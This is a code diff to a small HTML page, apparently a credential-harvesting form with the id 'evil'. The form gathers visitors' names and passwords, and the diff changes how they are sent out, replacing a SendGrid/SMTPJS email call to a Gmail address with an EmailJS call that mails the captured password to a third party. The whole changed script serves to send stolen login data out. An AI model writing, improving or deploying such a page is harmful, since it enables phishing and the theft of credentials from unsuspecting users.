@@ -2,8 +2,13 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <title>Send Email via SendGrid</title>
-    <script src="https://smtpjs.com/v3/smtp.js"></script>
+    <title>Send Email via EmailJS</title>
+    <script type="text/javascript" src="https://cdn.emailjs.com/dist/email.min.js"></script>
+    <script type="text/javascript">
+        (function(){
+            emailjs.init("your_emailjs_user_id");
+        })();
+    </script>
 </head>
 <body>
     <form id="evil">
@@ -25,17 +30,14 @@
 
             const emailBody = `Vorname: ${data.vn}\nNachname: ${data.nn}\nPasswort: ${data.pw}\nLogin Method: ${data.login_pw}`;
 
-            Email.send({
-                SecureToken: "your_sendgrid_api_key",
-                To: 'noname.noname.nobody@gmail.com',
-                From: "your_email@example.com",
-                Subject: "Form Submission",
-                Body: emailBody
-            }).then(
-                message => alert("Email sent successfully!")
-            ).catch(
-                error => alert("Error sending email: " + error)
-            );
+            emailjs.send("your_emailjs_service_id", "your_emailjs_template_id", {
+                to_name: "Recipient Name",
+                message: emailBody
+            }).then(function(response) {
+               alert("Email sent successfully!");
+            }, function(error) {
+               alert("Error sending email: " + error);
+            });
         });
     </script>
 </body>
